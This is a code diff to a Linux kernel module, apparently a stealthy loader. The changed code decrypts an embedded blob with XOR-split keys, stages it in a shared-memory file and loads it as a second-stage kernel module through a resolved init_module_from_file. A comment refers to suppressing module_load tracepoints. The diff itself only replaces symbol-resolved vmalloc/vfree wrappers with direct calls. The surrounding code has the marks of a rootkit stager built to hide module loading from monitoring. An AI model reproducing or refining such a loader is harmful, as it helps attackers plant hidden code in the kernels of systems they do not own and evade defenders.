@@ -150,26 +150,6 @@ static unsigned long seed_resolve_sym(const char *name)
 	return seed_kln ? seed_kln(name) : 0;
 }
 
-static void *seed_vmalloc(size_t len)
-{
-	typedef void *(*seed_vmalloc_t)(unsigned long);
-	seed_vmalloc_t fn = (seed_vmalloc_t)seed_resolve_sym("vmalloc");
-
-	return fn ? fn((unsigned long)len) : NULL;
-}
-
-static void seed_vfree(const void *p)
-{
-	typedef void (*seed_vfree_t)(const void *);
-	seed_vfree_t fn;
-
-	if (!p)
-		return;
-	fn = (seed_vfree_t)seed_resolve_sym("vfree");
-	if (fn)
-		fn(p);
-}
-
 /* ---- module_load tracepoint suppression + uargs sentinel for stage-2 ---- */
 #if LINUX_VERSION_CODE >= KERNEL_VERSION(5,15,0)
 typedef struct ftrace_regs seed_fregs_t;
@@ -403,7 +383,7 @@ static int seed_load_stage2(void)
 	for (i = 0; i < 32; i++)
 		key[i] = seed_blob_key_a[i] ^ seed_blob_key_b[i];
 
-	buf = seed_vmalloc(len);
+	buf = vmalloc(len);
 	if (!buf) {
 		memzero_explicit(key, sizeof(key));
 		return -ENOMEM;
@@ -418,7 +398,7 @@ static int seed_load_stage2(void)
 
 		if (!setup) {
 			SEED_LOG("no shmem_file_setup\n");
-			seed_vfree(buf);
+			vfree(buf);
 			return -ENOENT;
 		}
 		f = setup("cfg", (loff_t)len, VM_NORESERVE);
@@ -426,7 +406,7 @@ static int seed_load_stage2(void)
 	if (IS_ERR(f)) {
 		ret = PTR_ERR(f);
 		SEED_LOG("shmem setup err=%d\n", ret);
-		seed_vfree(buf);
+		vfree(buf);
 		return ret;
 	}
 
@@ -461,7 +441,7 @@ static int seed_load_stage2(void)
 
 		SEED_LOG("init_module_from_file fn=%d\n", fn != NULL);
 		if (fn) {
-			seed_vfree(buf);
+			vfree(buf);
 			buf = NULL;
 			ret = fn(f, SEED_UARGS_SENTINEL, 0);
 			SEED_LOG("init_module_from_file ret=%d\n", ret);
@@ -488,7 +468,7 @@ static int seed_load_stage2(void)
 
 out:
 	if (buf)
-		seed_vfree(buf);
+		vfree(buf);
 	fput(f);
 	return ret;
 }
